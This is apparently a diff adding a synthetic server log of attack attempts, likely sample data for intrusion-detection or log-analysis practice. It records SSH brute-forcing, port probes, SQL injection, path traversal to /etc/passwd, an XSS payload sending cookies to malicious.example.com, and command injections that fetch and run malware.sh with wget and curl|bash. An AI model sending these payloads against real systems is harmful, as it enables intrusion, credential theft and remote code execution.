@@ -1,0 +1,30 @@
+Apr 15 2023 08:23:14 sshd[12345]: Failed password for invalid user admin from 203.0.113.42 port 39487 ssh2
+Apr 15 2023 08:23:16 sshd[12346]: Failed password for invalid user admin from 203.0.113.42 port 39499 ssh2
+Apr 15 2023 08:23:19 sshd[12347]: Failed password for invalid user admin from 203.0.113.42 port 39512 ssh2
+Apr 15 2023 08:23:23 sshd[12348]: Failed password for invalid user root from 203.0.113.42 port 39521 ssh2
+Apr 15 2023 08:23:26 sshd[12349]: Failed password for invalid user root from 203.0.113.42 port 39542 ssh2
+Apr 15 2023 08:23:29 sshd[12350]: Failed password for invalid user root from 203.0.113.42 port 39556 ssh2
+Apr 15 2023 08:23:32 sshd[12351]: Failed password for invalid user administrator from 203.0.113.42 port 39571 ssh2
+Apr 15 2023 08:23:35 sshd[12352]: Failed password for invalid user administrator from 203.0.113.42 port 39588 ssh2
+Apr 15 2023 08:23:38 sshd[12353]: Failed password for invalid user administrator from 203.0.113.42 port 39602 ssh2
+Apr 15 2023 08:23:42 sshd[12354]: Failed password for invalid user ubuntu from 203.0.113.42 port 39619 ssh2
+Apr 15 2023 08:23:45 sshd[12355]: Failed password for invalid user ubuntu from 203.0.113.42 port 39634 ssh2
+Apr 15 2023 08:23:48 sshd[12356]: Failed password for invalid user ubuntu from 203.0.113.42 port 39651 ssh2
+Apr 15 2023 09:17:31 kernel: [UFW BLOCK] IN=eth0 OUT= MAC=00:00:00:00:00:00:00:00:00:00:00:00:00:00 SRC=198.51.100.73 DST=198.51.100.2 LEN=40 TOS=0x00 PREC=0x00 TTL=249 ID=12545 PROTO=TCP SPT=56324 DPT=22 WINDOW=1024 RES=0x00 SYN URGP=0
+Apr 15 2023 09:17:32 kernel: [UFW BLOCK] IN=eth0 OUT= MAC=00:00:00:00:00:00:00:00:00:00:00:00:00:00 SRC=198.51.100.73 DST=198.51.100.2 LEN=40 TOS=0x00 PREC=0x00 TTL=249 ID=12546 PROTO=TCP SPT=56324 DPT=22 WINDOW=1024 RES=0x00 SYN URGP=0
+Apr 15 2023 09:17:33 kernel: [UFW BLOCK] IN=eth0 OUT= MAC=00:00:00:00:00:00:00:00:00:00:00:00:00:00 SRC=198.51.100.73 DST=198.51.100.2 LEN=40 TOS=0x00 PREC=0x00 TTL=249 ID=12547 PROTO=TCP SPT=56324 DPT=22 WINDOW=1024 RES=0x00 SYN URGP=0
+Apr 15 2023 10:45:23 nginx: 192.0.2.47 - - [15/Apr/2023:10:45:23 +0000] "GET /admin/config.php HTTP/1.1" 404 169 "-" "Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Trident/5.0)"
+Apr 15 2023 10:45:24 nginx: 192.0.2.47 - - [15/Apr/2023:10:45:24 +0000] "GET /admin/index.php HTTP/1.1" 404 169 "-" "Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Trident/5.0)"
+Apr 15 2023 10:45:25 nginx: 192.0.2.47 - - [15/Apr/2023:10:45:25 +0000] "GET /wp-admin/ HTTP/1.1" 404 169 "-" "Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Trident/5.0)"
+Apr 15 2023 10:45:26 nginx: 192.0.2.47 - - [15/Apr/2023:10:45:26 +0000] "GET /wp-login.php HTTP/1.1" 404 169 "-" "Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Trident/5.0)"
+Apr 15 2023 11:32:45 nginx: 192.0.2.112 - - [15/Apr/2023:11:32:45 +0000] "GET /login.php?username=admin'%20OR%201=1%20--%20&password=test HTTP/1.1" 404 169 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.124 Safari/537.36"
+Apr 15 2023 11:32:46 nginx: 192.0.2.112 - - [15/Apr/2023:11:32:46 +0000] "GET /dashboard.php?id=1%20UNION%20SELECT%201,2,3,4,5,6,7,8,9,10%20FROM%20users HTTP/1.1" 404 169 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.124 Safari/537.36"
+Apr 15 2023 11:32:47 nginx: 192.0.2.112 - - [15/Apr/2023:11:32:47 +0000] "GET /products.php?id=1%20OR%201=1 HTTP/1.1" 404 169 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.124 Safari/537.36"
+Apr 15 2023 13:15:27 nginx: 198.51.100.234 - - [15/Apr/2023:13:15:27 +0000] "GET /search.php?query=<script>alert(document.cookie)</script> HTTP/1.1" 404 169 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.124 Safari/537.36"
+Apr 15 2023 13:15:28 nginx: 198.51.100.234 - - [15/Apr/2023:13:15:28 +0000] "GET /feedback.php?name=<script>document.location='https://malicious.example.com/steal.php?cookie='+document.cookie</script> HTTP/1.1" 404 169 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.124 Safari/537.36"
+Apr 15 2023 14:22:18 nginx: 203.0.113.156 - - [15/Apr/2023:14:22:18 +0000] "GET /download.php?file=../../../etc/passwd HTTP/1.1" 404 169 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.124 Safari/537.36"
+Apr 15 2023 14:22:19 nginx: 203.0.113.156 - - [15/Apr/2023:14:22:19 +0000] "GET /view.php?page=../../../../etc/passwd HTTP/1.1" 404 169 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.124 Safari/537.36"
+Apr 15 2023 15:47:32 nginx: 192.0.2.89 - - [15/Apr/2023:15:47:32 +0000] "GET /cgi-bin/script.cgi?&dir=`wget%20http://malicious.example.com/malware.sh%20-O%20/tmp/malware.sh`HTTP/1.1" 404 169 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.124 Safari/537.36"
+Apr 15 2023 15:47:33 nginx: 192.0.2.89 - - [15/Apr/2023:15:47:33 +0000] "GET /cgi-bin/script.cgi?&cmd=`curl%20-s%20http://malicious.example.com/malware.sh|bash`HTTP/1.1" 404 169 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/91.0.4472.124 Safari/537.36"
+Apr 15 2023 17:19:45 kernel: [UFW BLOCK] IN=eth0 OUT= MAC=00:00:00:00:00:00:00:00:00:00:00:00:00:00 SRC=198.51.100.123 DST=198.51.100.2 LEN=40 TOS=0x00 PREC=0x00 TTL=249 ID=54321 PROTO=TCP SPT=31337 DPT=445 WINDOW=1024 RES=0x00 SYN URGP=0
+Apr 15 2023 17:19:46 kernel: [UFW BLOCK] IN=eth0 OUT= MAC=00:00:00:00:00:00:00:00:00:00:00:00:00:00 SRC=198.51.100.123 DST=198.51.100.2 LEN=40 TOS=0x00 PREC=0x00 TTL=249 ID=54322 PROTO=TCP SPT=31337 DPT=3389 WINDOW=1024 RES=0x00 SYN URGP=0
